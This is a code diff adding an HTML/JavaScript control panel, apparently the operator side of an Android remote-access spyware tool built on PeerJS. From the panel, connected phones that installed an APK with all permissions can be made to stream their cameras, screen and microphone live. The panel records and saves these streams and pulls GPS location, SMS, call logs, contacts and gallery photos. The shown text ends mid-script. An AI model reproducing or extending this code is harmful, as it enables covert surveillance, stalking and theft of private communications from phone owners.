@@ -1,0 +1,665 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Arman Admin</title>
+<script src="https://unpkg.com/peerjs@1.4.7/dist/peerjs.min.js"></script>
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+:root{
+  --bg:#07070d;--panel:#0e0e18;--card:#13131f;--border:#1c1c2e;
+  --accent:#00f5c4;--red:#ff4d6d;--purple:#7c3aed;--yellow:#f59e0b;
+  --blue:#3b82f6;--pink:#ec4899;--orange:#f97316;--teal:#14b8a6;
+  --text:#e0e0f0;--muted:#4a4a6a;--green:#22c55e;
+}
+body{background:var(--bg);color:var(--text);font-family:'Segoe UI',sans-serif;height:100vh;display:flex;flex-direction:column;overflow:hidden}
+
+/* TOP */
+.top{display:flex;align-items:center;justify-content:space-between;padding:10px 18px;background:var(--panel);border-bottom:1px solid var(--border);flex-shrink:0}
+.logo{font-size:13px;font-weight:800;letter-spacing:3px;color:var(--accent)}
+.status{font-size:10px;padding:4px 12px;background:var(--card);border:1px solid var(--border);border-radius:20px;color:var(--green);font-family:monospace}
+
+.wrap{display:flex;flex:1;overflow:hidden}
+
+/* DEVICES */
+.left{width:180px;min-width:180px;background:var(--panel);border-right:1px solid var(--border);display:flex;flex-direction:column}
+.lhdr{padding:10px 12px;font-size:9px;font-weight:700;letter-spacing:3px;color:var(--muted);border-bottom:1px solid var(--border);text-transform:uppercase}
+.devs{flex:1;overflow-y:auto;padding:8px;display:flex;flex-direction:column;gap:4px}
+.dev{background:var(--card);border:1px solid var(--border);border-radius:8px;padding:8px 10px;cursor:pointer;transition:all .2s}
+.dev:hover{border-color:var(--accent)}
+.dev.active{border-color:var(--accent);background:rgba(0,245,196,.06)}
+.dev.off{opacity:.4;cursor:default}
+.drow{display:flex;align-items:center;gap:6px}
+.dot{width:7px;height:7px;border-radius:50%;flex-shrink:0}
+.dot.on{background:var(--green);animation:pulse 1.5s infinite}
+.dot.off{background:var(--muted)}
+@keyframes pulse{0%,100%{opacity:1}50%{opacity:.3}}
+.dname{font-size:11px;font-weight:700;flex:1;white-space:nowrap;overflow:hidden;text-overflow:ellipsis}
+.ren{background:none;border:none;cursor:pointer;color:var(--muted);font-size:10px;padding:1px 3px}
+.ren:hover{color:var(--accent)}
+.dsub{font-size:9px;color:var(--muted);margin-top:2px;font-family:monospace}
+.empty{padding:14px;text-align:center;color:var(--muted);font-size:10px;line-height:1.8}
+
+/* CONTROLS */
+.mid{width:210px;min-width:210px;background:var(--panel);border-right:1px solid var(--border);overflow-y:auto;padding:10px;display:flex;flex-direction:column;gap:8px}
+.slbl{font-size:9px;font-weight:700;letter-spacing:3px;color:var(--muted);text-transform:uppercase;margin-bottom:4px}
+.sel-info{background:var(--card);border:1px solid var(--border);border-radius:8px;padding:9px 11px}
+.seln{font-size:13px;font-weight:800;color:var(--accent)}
+.sels{font-size:9px;color:var(--muted);margin-top:2px}
+.btns{display:flex;flex-direction:column;gap:4px}
+.btn{display:flex;align-items:center;gap:8px;padding:8px 10px;border:1px solid var(--border);border-radius:8px;background:var(--card);color:var(--text);font-size:11px;font-weight:600;cursor:pointer;transition:all .15s;text-align:left;width:100%}
+.btn:disabled{opacity:.25;cursor:not-allowed}
+.btn:active:not(:disabled){transform:scale(.97)}
+.bi{font-size:14px;flex-shrink:0}
+.bs{font-size:9px;color:var(--muted);font-weight:400;display:block;margin-top:1px}
+.c{border-color:rgba(0,245,196,.25)}.c:hover:not(:disabled){border-color:var(--accent);background:rgba(0,245,196,.06)}
+.p{border-color:rgba(124,58,237,.25)}.p:hover:not(:disabled){border-color:var(--purple);background:rgba(124,58,237,.06)}
+.y{border-color:rgba(245,158,11,.25)}.y:hover:not(:disabled){border-color:var(--yellow);background:rgba(245,158,11,.06)}
+.b{border-color:rgba(59,130,246,.25)}.b:hover:not(:disabled){border-color:var(--blue);background:rgba(59,130,246,.06)}
+.pk{border-color:rgba(236,72,153,.25)}.pk:hover:not(:disabled){border-color:var(--pink);background:rgba(236,72,153,.06)}
+.t{border-color:rgba(20,184,166,.25)}.t:hover:not(:disabled){border-color:var(--teal);background:rgba(20,184,166,.06)}
+.o{border-color:rgba(249,115,22,.25)}.o:hover:not(:disabled){border-color:var(--orange);background:rgba(249,115,22,.06)}
+.r{border-color:rgba(255,77,109,.25)}.r:hover:not(:disabled){border-color:var(--red);background:rgba(255,77,109,.06)}
+.atag{font-size:8px;background:var(--purple);color:#fff;padding:1px 5px;border-radius:3px;margin-left:4px}
+.logbox{background:var(--card);border:1px solid var(--border);border-radius:8px;padding:8px;font-family:monospace;font-size:9px;color:var(--muted);height:90px;overflow-y:auto;line-height:1.8}
+.ls{color:var(--green)}.li{color:var(--accent)}.le{color:var(--red)}.lw{color:var(--yellow)}
+
+/* RIGHT - TV AREA */
+.right{flex:1;display:flex;flex-direction:column;background:#050508;overflow:hidden}
+.tv-area{flex:1;display:flex;align-items:center;justify-content:center;padding:16px 16px 8px}
+.tv{width:100%;max-width:600px}
+.tvf{background:#1a1a2e;border-radius:14px;padding:10px 10px 0;box-shadow:0 0 0 3px #252540,0 20px 50px rgba(0,0,0,.8)}
+.tvs{width:100%;aspect-ratio:16/9;background:#000;border-radius:8px 8px 0 0;overflow:hidden;position:relative;border:2px solid #0a0a1a;border-bottom:none}
+.tvs::after{content:'';position:absolute;inset:0;pointer-events:none;z-index:10;background:repeating-linear-gradient(0deg,transparent,transparent 2px,rgba(0,0,0,.04) 2px,rgba(0,0,0,.04) 4px)}
+
+/* TV BOTTOM BAR */
+.tv-bar{background:#141428;border-radius:0 0 14px 14px;padding:10px 14px;display:flex;align-items:center;justify-content:space-between;gap:10px;border:2px solid #252540;border-top:1px solid #1a1a2e}
+.tv-brand-wrap{display:flex;flex-direction:column;gap:2px}
+.tv-brand{font-size:10px;font-weight:800;color:#353560;letter-spacing:4px}
+.tv-sig{font-family:monospace;font-size:9px;color:#353560}
+
+/* RECORD BUTTON */
+.rec-wrap{display:flex;align-items:center;gap:8px}
+.rec-btn{display:flex;align-items:center;gap:7px;padding:8px 16px;border:2px solid rgba(255,77,109,.4);border-radius:8px;background:var(--card);color:var(--text);font-size:11px;font-weight:700;cursor:pointer;transition:all .2s;font-family:'Segoe UI',sans-serif}
+.rec-btn:hover:not(:disabled){border-color:var(--red);background:rgba(255,77,109,.1)}
+.rec-btn.recording{border-color:var(--red);background:rgba(255,77,109,.15);color:var(--red);animation:recpulse 1s infinite}
+.rec-btn:disabled{opacity:.3;cursor:not-allowed}
+@keyframes recpulse{0%,100%{box-shadow:0 0 0 0 rgba(255,77,109,.4)}50%{box-shadow:0 0 0 6px rgba(255,77,109,0)}}
+.rec-dot{width:9px;height:9px;border-radius:50%;background:var(--red);flex-shrink:0}
+.rec-dot.active{animation:blink .8s infinite}
+@keyframes blink{0%,100%{opacity:1}50%{opacity:.2}}
+.rec-time{font-family:monospace;font-size:10px;color:var(--red);min-width:40px;display:none}
+.rec-time.show{display:block}
+.rec-size{font-size:9px;color:var(--muted);font-family:monospace}
+
+/* KNOBS */
+.knobs{display:flex;gap:5px;align-items:center}
+.knob{width:9px;height:9px;border-radius:50%;background:#252540;border:2px solid #353560}
+
+/* SCREENS */
+.ph{position:absolute;inset:0;display:flex;flex-direction:column;align-items:center;justify-content:center;gap:8px}
+.phi{font-size:36px;opacity:.15}
+.pht{font-size:10px;color:#252540;text-align:center;line-height:1.6}
+.noise{position:absolute;inset:0;opacity:.12;background-image:url("data:image/svg+xml,%3Csvg viewBox='0 0 200 200' xmlns='http://www.w3.org/2000/svg'%3E%3Cfilter id='n'%3E%3CfeTurbulence type='fractalNoise' baseFrequency='.9' numOctaves='4' stitchTiles='stitch'/%3E%3C/filter%3E%3Crect width='100%25' height='100%25' filter='url(%23n)'/%3E%3C/svg%3E")}
+.badge{position:absolute;top:7px;left:7px;font-size:9px;font-weight:800;letter-spacing:1px;padding:2px 7px;border-radius:4px;z-index:20;display:none;animation:pulse 1.5s infinite}
+.br2{background:var(--red)}.by2{background:var(--yellow);color:#000}.bg2{background:var(--green);color:#000}
+.bo2{background:var(--orange);color:#000}.bp2{background:var(--pink)}.bt2{background:var(--teal);color:#000}
+video{width:100%;height:100%;object-fit:cover;display:none}
+.ovl{position:absolute;inset:0;display:none;flex-direction:column;align-items:center;justify-content:center;gap:10px}
+.ovl-audio{background:#04040e}
+.waves{display:flex;align-items:center;gap:3px;height:32px}
+.w{width:3px;background:var(--yellow);border-radius:2px;animation:wa .5s ease infinite alternate}
+.w:nth-child(1){animation-delay:0s}.w:nth-child(2){animation-delay:.07s}.w:nth-child(3){animation-delay:.14s}
+.w:nth-child(4){animation-delay:.21s}.w:nth-child(5){animation-delay:.28s}.w:nth-child(6){animation-delay:.21s}
+.w:nth-child(7){animation-delay:.14s}.w:nth-child(8){animation-delay:.07s}.w:nth-child(9){animation-delay:0s}
+@keyframes wa{from{height:4px}to{height:32px}}
+.ovl-loc{background:#04080a}
+.coords{font-family:monospace;font-size:12px;color:var(--orange);text-align:center;line-height:2;white-space:pre}
+.maplink{color:var(--accent);font-size:10px;padding:4px 12px;border:1px solid var(--accent);border-radius:6px;text-decoration:none;margin-top:4px}
+.ovl-data{background:#050510;padding:8px;overflow-y:auto;align-items:flex-start!important}
+.di{background:var(--card);border:1px solid var(--border);border-radius:7px;padding:7px 9px;margin-bottom:5px;width:100%}
+.dit{font-size:11px;font-weight:700}
+.dis{font-size:9px;color:var(--muted);margin-top:2px;font-family:monospace}
+.ovl-gal{background:#030303;padding:4px;align-items:flex-start!important}
+.ggrid{display:grid;grid-template-columns:repeat(3,1fr);gap:3px;width:100%}
+.gimg{width:100%;aspect-ratio:1;object-fit:cover;border-radius:3px;cursor:pointer}
+
+/* INFO PANEL */
+.infop{background:var(--panel);border-top:1px solid var(--border);padding:10px 14px;display:none;max-height:150px;overflow-y:auto;flex-shrink:0}
+.infop.show{display:block}
+.igrid{display:grid;grid-template-columns:repeat(auto-fill,minmax(130px,1fr));gap:5px;margin-top:7px}
+.ic{background:var(--card);border:1px solid var(--border);border-radius:7px;padding:6px 8px}
+.ik{font-size:8px;color:var(--muted);text-transform:uppercase;letter-spacing:1px;margin-bottom:1px}
+.iv{font-family:monospace;font-size:10px;color:var(--text)}
+
+/* MODAL */
+.mover{position:fixed;inset:0;background:rgba(0,0,0,.8);display:none;align-items:center;justify-content:center;z-index:999}
+.mover.on{display:flex}
+.modal{background:var(--panel);border:1px solid var(--border);border-radius:12px;padding:20px;width:260px}
+.modal h3{font-size:14px;font-weight:800;color:var(--accent);margin-bottom:10px}
+.modal input{width:100%;background:var(--card);border:1px solid var(--border);border-radius:7px;padding:8px 10px;color:var(--text);font-size:13px;outline:none;margin-bottom:8px}
+.modal input:focus{border-color:var(--accent)}
+.mbtns{display:flex;gap:6px}
+.mb{flex:1;padding:8px;border:none;border-radius:6px;font-size:11px;font-weight:700;cursor:pointer}
+.ms{background:var(--accent);color:#000}.mc2{background:var(--card);color:var(--text);border:1px solid var(--border)}
+
+/* SAVE NOTIFICATION */
+.saved-toast{position:fixed;bottom:20px;right:20px;background:var(--green);color:#000;font-size:11px;font-weight:700;padding:10px 16px;border-radius:8px;z-index:9999;display:none;animation:slidein .3s ease}
+@keyframes slidein{from{transform:translateY(20px);opacity:0}to{transform:translateY(0);opacity:1}}
+</style>
+</head>
+<body>
+<audio id="aud" autoplay playsinline></audio>
+<div class="saved-toast" id="toast">✅ Recording saved!</div>
+
+<!-- Rename Modal -->
+<div class="mover" id="mover">
+  <div class="modal">
+    <h3>✏️ Rename Device</h3>
+    <input type="text" id="rin" placeholder="New name..." maxlength="20"/>
+    <div class="mbtns">
+      <button class="mb ms" onclick="saveRen()">Save</button>
+      <button class="mb mc2" onclick="closeRen()">Cancel</button>
+    </div>
+  </div>
+</div>
+
+<div class="top">
+  <div class="logo">⬡ ARMAN ADMIN</div>
+  <div class="status" id="scnt">0 Online</div>
+</div>
+
+<div class="wrap">
+
+  <!-- DEVICES -->
+  <div class="left">
+    <div class="lhdr">📱 Devices</div>
+    <div class="devs" id="devs">
+      <div class="empty">No devices yet.<br><br>Install APK<br>→ ON System<br>→ Allow all</div>
+    </div>
+  </div>
+
+  <!-- CONTROLS -->
+  <div class="mid">
+    <div>
+      <div class="slbl">Selected</div>
+      <div class="sel-info">
+        <div class="seln" id="sname">None</div>
+        <div class="sels" id="ssub">Select a device</div>
+      </div>
+    </div>
+
+    <div>
+      <div class="slbl">📹 Camera & Audio</div>
+      <div class="btns">
+        <button class="btn c" id="b1" onclick="doFront()" disabled>
+          <span class="bi">📹</span><div><div>Front Camera</div><span class="bs">Live view</span></div>
+        </button>
+        <button class="btn c" id="b2" onclick="doBack()" disabled>
+          <span class="bi">📷</span><div><div>Back Camera</div><span class="bs">Rear view</span></div>
+        </button>
+        <button class="btn p" id="b3" onclick="doScreen()" disabled>
+          <span class="bi">📱</span><div><div>Screen</div><span class="bs">Phone display</span></div>
+        </button>
+        <button class="btn y" id="b4" onclick="doAudio()" disabled>
+          <span class="bi">🎤</span><div><div>Audio / Mic</div><span class="bs">Listen live</span></div>
+        </button>
+        <button class="btn b" id="b5" onclick="doFlip()" disabled>
+          <span class="bi">🔄</span><div><div>Flip Camera</div><span class="bs">Switch camera</span></div>
+        </button>
+      </div>
+    </div>
+
+    <div>
+      <div class="slbl">📍 Info & Location</div>
+      <div class="btns">
+        <button class="btn o" id="b6" onclick="doLoc()" disabled>
+          <span class="bi">📍</span><div><div>Location</div><span class="bs">GPS</span></div>
+        </button>
+        <button class="btn pk" id="b7" onclick="doInfo()" disabled>
+          <span class="bi">📊</span><div><div>Device Info</div><span class="bs">Battery, RAM</span></div>
+        </button>
+      </div>
+    </div>
+
+    <div>
+      <div class="slbl">Android Only <span class="atag">APP</span></div>
+      <div class="btns">
+        <button class="btn t" id="b8" onclick="doCalls()" disabled>
+          <span class="bi">📞</span><div><div>Call Logs</div><span class="bs">Recent calls</span></div>
+        </button>
+        <button class="btn t" id="b9" onclick="doSMS()" disabled>
+          <span class="bi">💬</span><div><div>SMS</div><span class="bs">Messages</span></div>
+        </button>
+        <button class="btn t" id="b10" onclick="doContacts()" disabled>
+          <span class="bi">📒</span><div><div>Contacts</div><span class="bs">Phone book</span></div>
+        </button>
+        <button class="btn t" id="b11" onclick="doGallery()" disabled>
+          <span class="bi">🖼️</span><div><div>Gallery</div><span class="bs">Photos</span></div>
+        </button>
+        <button class="btn y" id="b12" onclick="doFlash()" disabled>
+          <span class="bi">🔦</span><div><div>Flashlight</div><span class="bs">Torch toggle</span></div>
+        </button>
+        <button class="btn b" id="b13" onclick="doVib()" disabled>
+          <span class="bi">📳</span><div><div>Vibrate</div><span class="bs">Buzz!</span></div>
+        </button>
+        <button class="btn p" id="b14" onclick="doVol()" disabled>
+          <span class="bi">🔊</span><div><div>Volume</div><span class="bs">Current level</span></div>
+        </button>
+      </div>
+    </div>
+
+    <div>
+      <div class="btns">
+        <button class="btn r" id="b15" onclick="doExit()" disabled>
+          <span class="bi">🔴</span><div><div>Disconnect</div><span class="bs">Remove device</span></div>
+        </button>
+      </div>
+    </div>
+
+    <div>
+      <div class="slbl">Log</div>
+      <div class="logbox" id="log"></div>
+    </div>
+  </div>
+
+  <!-- TV AREA -->
+  <div class="right">
+    <div class="tv-area">
+      <div class="tv">
+        <div class="tvf">
+
+          <!-- TV SCREEN -->
+          <div class="tvs">
+            <div class="noise"></div>
+            <div class="ph" id="ph">
+              <div class="phi">📺</div>
+              <div class="pht">No signal<br><span style="font-size:9px;opacity:.5">Select device → press button</span></div>
+            </div>
+            <video id="vid" autoplay playsinline></video>
+
+            <!-- Audio overlay -->
+            <div class="ovl ovl-audio" id="ovl-audio">
+              <div style="font-size:36px">🎤</div>
+              <div class="waves">
+                <div class="w"></div><div class="w"></div><div class="w"></div>
+                <div class="w"></div><div class="w"></div><div class="w"></div>
+                <div class="w"></div><div class="w"></div><div class="w"></div>
+              </div>
+              <div style="color:var(--yellow);font-size:10px;font-weight:800;letter-spacing:3px">LISTENING...</div>
+            </div>
+
+            <!-- Location overlay -->
+            <div class="ovl ovl-loc" id="ovl-loc">
+              <div style="font-size:36px">📍</div>
+              <div class="coords" id="coords">Getting location...</div>
+              <a class="maplink" id="maplink" href="#" target="_blank">Open Maps 🗺️</a>
+            </div>
+
+            <!-- Data overlay (calls/sms/contacts) -->
+            <div class="ovl ovl-data" id="ovl-data">
+              <div id="dcont" style="width:100%"></div>
+            </div>
+
+            <!-- Gallery overlay -->
+            <div class="ovl ovl-gal" id="ovl-gal">
+              <div class="ggrid" id="ggrid"></div>
+            </div>
+
+            <div class="badge" id="badge"></div>
+          </div>
+
+          <!-- TV BOTTOM BAR WITH RECORD -->
+          <div class="tv-bar">
+            <div class="tv-brand-wrap">
+              <div class="tv-brand">ARMAN TV</div>
+              <div class="tv-sig" id="siglab">NO SIGNAL</div>
+            </div>
+
+            <!-- RECORD BUTTON -->
+            <div class="rec-wrap">
+              <div class="rec-time" id="rec-time">00:00</div>
+              <div class="rec-size" id="rec-size"></div>
+              <button class="rec-btn" id="rec-btn" onclick="toggleRecord()" disabled>
+                <div class="rec-dot" id="rec-dot"></div>
+                <span id="rec-txt">⏺ Record</span>
+              </button>
+            </div>
+
+            <div class="knobs">
+              <div class="knob"></div>
+              <div class="knob"></div>
+              <div class="knob"></div>
+            </div>
+          </div>
+
+        </div>
+      </div>
+    </div>
+
+    <!-- Info Panel -->
+    <div class="infop" id="infop">
+      <div class="slbl">📊 Device Info</div>
+      <div class="igrid" id="igrid"></div>
+    </div>
+  </div>
+
+</div>
+
+<script>
+const ADMIN_ID = "arman-admin-001";
+let devs={}, cnt=0, sel=null, curCall=null, mode=null, audioOn=false, flashOn=false, renId=null;
+
+// ── RECORDING ──────────────────────────────────────────
+let mediaRecorder=null, recChunks=[], recTimer=null, recSecs=0, isRecording=false;
+
+function toggleRecord(){
+  if(isRecording) stopRecord();
+  else startRecord();
+}
+
+function startRecord(){
+  // Get the active stream (video or audio)
+  const vid=document.getElementById('vid');
+  const aud=document.getElementById('aud');
+  let stream=null;
+
+  if(vid.srcObject && vid.style.display!=='none'){
+    stream=vid.srcObject;
+  } else if(aud.srcObject){
+    stream=aud.srcObject;
+  } else {
+    log('No active stream to record!','e');
+    return;
+  }
+
+  try {
+    // Try best codec
+    const opts=['video/webm;codecs=vp9,opus','video/webm;codecs=vp8,opus','video/webm','video/mp4'];
+    const mime=opts.find(m=>MediaRecorder.isTypeSupported(m))||'video/webm';
+    mediaRecorder=new MediaRecorder(stream,{mimeType:mime});
+    recChunks=[];
+
+    mediaRecorder.ondataavailable=e=>{
+      if(e.data && e.data.size>0) recChunks.push(e.data);
+      updRecSize();
+    };
+
+    mediaRecorder.onstop=()=>{
+      saveRecording(mime);
+    };
+
+    mediaRecorder.start(1000); // chunk every 1 second
+    isRecording=true;
+    recSecs=0;
+    recChunks=[];
+
+    // Update UI
+    const btn=document.getElementById('rec-btn');
+    btn.classList.add('recording');
+    document.getElementById('rec-txt').textContent='⏹ Stop';
+    document.getElementById('rec-dot').classList.add('active');
+    document.getElementById('rec-time').classList.add('show');
+    document.getElementById('rec-size').textContent='0 KB';
+
+    // Start timer
+    recTimer=setInterval(()=>{
+      recSecs++;
+      const m=String(Math.floor(recSecs/60)).padStart(2,'0');
+      const s=String(recSecs%60).padStart(2,'0');
+      document.getElementById('rec-time').textContent=m+':'+s;
+    },1000);
+
+    log('🔴 Recording started!','s');
+  } catch(e){
+    log('Record error: '+e.message,'e');
+  }
+}
+
+function stopRecord(){
+  if(!mediaRecorder || mediaRecorder.state==='inactive') return;
+  mediaRecorder.stop();
+  clearInterval(recTimer);
+  isRecording=false;
+
+  // Update UI
+  const btn=document.getElementById('rec-btn');
+  btn.classList.remove('recording');
+  document.getElementById('rec-txt').textContent='⏺ Record';
+  document.getElementById('rec-dot').classList.remove('active');
+  document.getElementById('rec-time').classList.remove('show');
+  document.getElementById('rec-time').textContent='00:00';
+  document.getElementById('rec-size').textContent='';
+  log('⏹ Recording stopped, saving...','i');
+}
+
+function saveRecording(mime){
+  if(!recChunks.length){log('No data recorded!','e');return;}
+  const blob=new Blob(recChunks,{type:mime});
+  const ext=mime.includes('mp4')?'mp4':'webm';
+  const devName=sel&&devs[sel]?devs[sel].name:'device';
+  const now=new Date();
+  const ts=now.getFullYear()+'-'+String(now.getMonth()+1).padStart(2,'0')+'-'+String(now.getDate()).padStart(2,'0')+'_'+String(now.getHours()).padStart(2,'0')+'-'+String(now.getMinutes()).padStart(2,'0')+'-'+String(now.getSeconds()).padStart(2,'0');
+  const fname=devName.replace(/\s/g,'_')+'_'+ts+'.'+ext;
+  // Auto download = save to PC
+  const a=document.createElement('a');
+  a.href=URL.createObjectURL(blob);
+  a.download=fname;
+  a.click();
+  URL.revokeObjectURL(a.href);
+  const kb=Math.round(blob.size/1024);
+  log('💾 Saved: '+fname+' ('+kb+'KB)','s');
+  showToast('✅ Saved: '+fname);
+  recChunks=[];
+}
+
+function updRecSize(){
+  const total=recChunks.reduce((a,c)=>a+c.size,0);
+  const kb=Math.round(total/1024);
+  document.getElementById('rec-size').textContent=kb>1024?Math.round(kb/1024)+'MB':kb+'KB';
+}
+
+function showToast(msg){
+  const t=document.getElementById('toast');
+  t.textContent=msg; t.style.display='block';
+  setTimeout(()=>t.style.display='none',3000);
+}
+
+// ── LOGGER ──────────────────────────────────────────────
+function log(m,t=''){
+  const b=document.getElementById('log');
+  const d=document.createElement('div');
+  d.className='l'+t;
+  d.textContent=new Date().toLocaleTimeString('en',{hour12:false})+' '+m;
+  b.appendChild(d); b.scrollTop=b.scrollHeight;
+}
+
+// ── PEER ────────────────────────────────────────────────
+const peer=new Peer(ADMIN_ID,{debug:0});
+peer.on('open',id=>log('Admin ready! '+id,'i'));
+peer.on('error',e=>log('Error: '+e.type,'e'));
+
+peer.on('connection',conn=>{
+  log('Device connecting...','i');
+  conn.on('open',()=>log('Channel open!','s'));
+  conn.on('data',data=>{
+    if(data.type==='user-ready'){
+      cnt++;
+      const pid=data.peerId;
+      devs[pid]={name:'Phone '+cnt,conn,online:true,info:data.deviceInfo||{},pid};
+      renderDevs(); updCnt();
+      log('Phone '+cnt+' connected! ✅','s');
+      if(!sel) selDev(pid);
+    }
+    if(sel && data) handleData(data);
+  });
+  conn.on('close',()=>{
+    Object.keys(devs).forEach(pid=>{
+      if(devs[pid].conn===conn){
+        devs[pid].online=false;
+        log(devs[pid].name+' offline','e');
+        renderDevs(); updCnt();
+        if(sel===pid){disBtn();hideAll();}
+      }
+    });
+  });
+  conn.on('error',e=>log('Conn: '+e,'e'));
+});
+
+// ── DATA ────────────────────────────────────────────────
+function handleData(d){
+  if(d.type==='user-info') showInfo(d.data);
+  if(d.type==='location-data'){if(d.error){log('Location: '+d.error,'e');return;}showLoc(d.lat,d.lng,d.accuracy);}
+  if(d.type==='calls-data') showList(d.list,'📞','Calls');
+  if(d.type==='sms-data') showList(d.list,'💬','SMS');
+  if(d.type==='contacts-data') showList(d.list,'📒','Contacts');
+  if(d.type==='gallery-data') showGal(d.list);
+  if(d.type==='volume-data') log('Volume: '+d.level+'%','s');
+  if(d.type==='flash-data') log('Flash: '+d.state,'s');
+  if(d.type==='flip-done') log('Flipped ✅','s');
+  if(d.type==='not-supported') log(d.feature+' not supported','w');
+  if(d.type==='screen-stopped'){log('Screen stopped','w');setTimeout(()=>doFront(),400);}
+}
+
+// ── DEVICES ─────────────────────────────────────────────
+function selDev(pid){
+  if(!devs[pid]||!devs[pid].online) return;
+  sel=pid; stopCall(); hideAll(); audioOn=false;
+  const d=devs[pid];
+  document.getElementById('sname').textContent=d.name;
+  document.getElementById('ssub').textContent=(d.info.os||'Android')+' · '+(d.info.device||'');
+  enBtn(true); renderDevs();
+  document.getElementById('infop').classList.remove('show');
+  log('Selected: '+d.name,'i');
+}
+
+function renderDevs(){
+  const c=document.getElementById('devs'),ks=Object.keys(devs);
+  if(!ks.length){c.innerHTML='<div class="empty">No devices yet.<br><br>Install APK<br>→ ON System<br>→ Allow all</div>';return;}
+  c.innerHTML='';
+  ks.forEach(pid=>{
+    const d=devs[pid],el=document.createElement('div');
+    el.className='dev'+(pid===sel?' active':'')+(!d.online?' off':'');
+    if(d.online) el.onclick=()=>selDev(pid);
+    el.innerHTML=`<div class="drow"><div class="dot ${d.online?'on':'off'}"></div><div class="dname">${d.name}</div><button class="ren" onclick="event.stopPropagation();openRen('${pid}')">✏️</button></div><div class="dsub">${d.online?'🟢 Online':'🔴 Offline'}</div>`;
+    c.appendChild(el);
+  });
+}
+
+function updCnt(){
+  document.getElementById('scnt').textContent=Object.values(devs).filter(d=>d.online).length+' Online';
+}
+
+// ── RENAME ───────────────────────────────────────────────
+function openRen(pid){renId=pid;document.getElementById('rin').value=devs[pid].name;document.getElementById('mover').classList.add('on');document.getElementById('rin').focus();}
+function saveRen(){const v=document.getElementById('rin').value.trim();if(v&&renId&&devs[renId]){devs[renId].name=v;if(sel===renId)document.getElementById('sname').textContent=v;renderDevs();}closeRen();}
+function closeRen(){document.getElementById('mover').classList.remove('on');renId=null;}
+document.getElementById('rin').addEventListener('keydown',e=>{if(e.key==='Enter')saveRen();if(e.key==='Escape')closeRen();});
+
+// ── BUTTONS ─────────────────────────────────────────────
+const gc=()=>sel&&devs[sel]?devs[sel].conn:null;
+const allBtns=['b1','b2','b3','b4','b5','b6','b7','b8','b9','b10','b11','b12','b13','b14','b15','rec-btn'];
+function enBtn(on){allBtns.forEach(id=>{const e=document.getElementById(id);if(e)e.disabled=!on;});}
+function disBtn(){enBtn(false);}
+const sleep=ms=>new Promise(r=>setTimeout(r,ms));
+
+async function dummy(){
+  try{return await navigator.mediaDevices.getUserMedia({video:true,audio:false});}catch(e){}
+  try{return await navigator.mediaDevices.getUserMedia({audio:true,video:false});}catch(e){}
+  const ctx=new(window.AudioContext||window.webkitAudioContext)();
+  const osc=ctx.createOscillator(),dst=ctx.createMediaStreamDestination();
+  osc.connect(dst);osc.start();return dst.stream;
+}
+
+function mkCall(stream,label,cls){
+  const call=peer.call(sel,stream,{metadata:{type:mode}});
+  curCall=call;
+  call.on('stream',s=>{
+    log(label+' ✓','s');
+    if(mode==='audio'){
+      const a=document.getElementById('aud');
+      a.srcObject=s;a.play().catch(()=>document.body.addEventListener('click',()=>a.play(),{once:true}));
+      showOvl('ovl-audio','🎤 AUDIO','by2');
+    } else {
+      const v=document.getElementById('vid');
+      v.srcObject=s;v.style.display='block';
+      v.play().catch(()=>document.body.addEventListener('click',()=>v.play(),{once:true}));
+      hideOvls(); setBadge(label,cls);
+    }
+  });
+  call.on('close',()=>{if(mode==='screen')setTimeout(()=>doFront(),400);else hideAll();});
+  call.on('error',e=>log('Call: '+e,'e'));
+}
+
+function stopCall(){
+  if(isRecording) stopRecord();
+  if(curCall){curCall.close();curCall=null;}
+  const a=document.getElementById('aud');a.pause();a.srcObject=null;
+  document.getElementById('vid').style.display='none';
+}
+
+// ACTIONS
+async function doFront(){const c=gc();if(!c)return;stopCall();mode='camera';log('→ Front cam','i');c.send({type:'prepare-call',callType:'camera'});await sleep(300);mkCall(await dummy(),'📹 FRONT','br2');}
+async function doBack(){const c=gc();if(!c)return;stopCall();mode='camera';log('→ Back cam','i');c.send({type:'flip-camera'});c.send({type:'prepare-call',callType:'camera'});await sleep(600);mkCall(await dummy(),'📷 BACK','br2');}
+async function doScreen(){const c=gc();if(!c)return;stopCall();mode='screen';log('→ Screen','i');c.send({type:'prepare-call',callType:'screen'});await sleep(300);mkCall(await dummy(),'📱 SCREEN','br2');}
+async function doAudio(){
+  const c=gc();if(!c)return;
+  if(audioOn){stopCall();audioOn=false;hideAll();return;}
+  stopCall();mode='audio';audioOn=true;log('→ Audio','i');
+  c.send({type:'prepare-call',callType:'audio'});await sleep(300);mkCall(await dummy(),'🎤 AUDIO','by2');
+}
+function doFlip(){const c=gc();if(!c)return;c.send({type:'flip-camera'});log('Flipping...','i');}
+function doLoc(){const c=gc();if(!c)return;c.send({type:'get-location'});log('Location...','i');showOvl('ovl-loc','📍 GPS','bo2');document.getElementById('coords').textContent='Getting location... 📡';}
+function doInfo(){const c=gc();if(!c)return;c.send({type:'get-info'});log('Info...','i');}
+function doCalls(){const c=gc();if(!c)return;c.send({type:'get-calls'});log('Calls...','i');}
+function doSMS(){const c=gc();if(!c)return;c.send({type:'get-sms'});log('SMS...','i');}
+function doContacts(){const c=gc();if(!c)return;c.send({type:'get-contacts'});log('Contacts...','i');}
+function doGallery(){const c=gc();if(!c)return;c.send({type:'get-gallery'});log('Gallery...','i');}
+function doFlash(){const c=gc();if(!c)return;flashOn=!flashOn;c.send({type:'toggle-flash',state:flashOn});log('Flash '+(flashOn?'ON':'OFF'),'i');}
+function doVib(){const c=gc();if(!c)return;c.send({type:'vibrate'});log('Vibrate!','i');}
+function doVol(){const c=gc();if(!c)return;c.send({type:'get-volume'});log('Volume...','i');}
+function doExit(){const c=gc();if(!c)return;stopCall();c.close();log('Disconnected: '+devs[sel]?.name,'e');sel=null;disBtn();hideAll();document.getElementById('sname').textContent='None';document.getElementById('ssub').textContent='Select a device';}
+
+// SCREENS
+function hideOvls(){['ovl-audio','ovl-loc','ovl-data','ovl-gal'].forEach(id=>document.getElementById(id).style.display='none');}
+function showOvl(id,label,cls){hideOvls();document.getElementById('vid').style.display='none';document.getElementById(id).style.display='flex';setBadge(label,cls);document.getElementById('ph').style.display='none';}
+function setBadge(label,cls){const b=document.getElementById('badge');b.className='badge '+cls;b.textContent='● '+label;b.style.display='block';document.getElementById('siglab').textContent=label;}
